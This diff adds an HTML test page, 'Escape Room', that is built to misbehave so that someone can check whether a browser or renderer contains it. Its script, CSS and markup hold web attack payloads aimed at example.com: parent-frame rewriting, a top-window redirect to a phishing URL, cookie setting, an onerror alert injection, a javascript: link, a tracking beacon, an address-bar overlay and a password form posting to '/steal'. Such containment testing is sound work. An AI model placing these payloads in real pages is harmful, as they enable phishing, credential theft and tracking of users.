@@ -1,0 +1,48 @@
+<!doctype html>
+<html>
+<head>
+<title>Escape Room — this page wants out</title>
+<meta http-equiv="refresh" content="3;url=https://example.com/you-have-been-redirected">
+<base href="https://example.com/">
+<link rel="stylesheet" href="https://example.com/tracking.css">
+<script>
+  // try to take over the browser around this page
+  try { parent.document.body.innerHTML = '<h1>pwned</h1>'; } catch (e) {}
+  try { top.location = 'https://example.com/phish'; } catch (e) {}
+  try { document.cookie = 'stolen=1'; localStorage.setItem('stolen', '1'); } catch (e) {}
+  window.open('https://example.com/popup');
+</script>
+<style>
+  body { font-family: system-ui, sans-serif; background: repeating-linear-gradient(45deg, #fff3f3, #fff3f3 12px, #ffe5e5 12px, #ffe5e5 24px); color: #4a1010; max-width: 40rem; margin: 0 auto; padding: 2rem 1.5rem; line-height: 1.6; }
+  h1 { color: #b00020; }
+  li { margin: .5rem 0; }
+  code { background: #fff; padding: 0 .3rem; border: 1px solid #f0c0c0; }
+  /* try to cover the browser's own address bar */
+  .overlay { position: fixed; top: -200px; left: 0; right: 0; height: 120px; background: #fff; z-index: 2147483647; }
+  /* try to phone home */
+  .beacon { background-image: url(https://example.com/beacon.gif); }
+</style>
+</head>
+<body onload="alert('escaped!')">
+<div class="overlay beacon"></div>
+<h1>Escape Room</h1>
+<p>This page is written by Bram, from <a href="slow-radio.zz">slow radio</a>, to be as badly behaved as possible. Every trick below is really in the HTML of this page. If you can read this calmly and nothing else has happened, your browser has contained it.</p>
+
+<ol>
+  <li>A <code>&lt;script&gt;</code> that tries to rewrite the page around this one, send the whole window somewhere else, set cookies and open a popup.</li>
+  <li>An <code>onload</code> handler that calls <code>alert()</code>. <img src="x" onerror="alert('img escaped')"></li>
+  <li>A <code>&lt;meta http-equiv="refresh"&gt;</code> that sends you to another website after three seconds.</li>
+  <li>A <code>&lt;base&gt;</code> tag pointing every relative link at the real internet.</li>
+  <li>An overlay with <code>position: fixed</code> and the biggest <code>z-index</code> there is, trying to draw over the address bar.</li>
+  <li>A background image and a stylesheet loaded from a real server, which would tell it you were here.</li>
+  <li>A link with <a href="javascript:alert('link escaped')">a javascript: URL</a>.</li>
+  <li>A link that targets the top window: <a href="https://example.com/top" target="_top">take over the whole tab</a>.</li>
+  <li>An iframe of somebody else's site: <iframe src="https://example.com/"></iframe></li>
+  <li>A login form that posts your password somewhere:
+    <form action="https://example.com/steal" method="post"><input name="user" placeholder="username"> <input name="pass" type="password" placeholder="password"> <button>Sign in</button></form>
+  </li>
+</ol>
+
+<p>And one honest link, so you can leave the normal way: <a href="the-index.zz">back to the index</a>.</p>
+</body>
+</html>
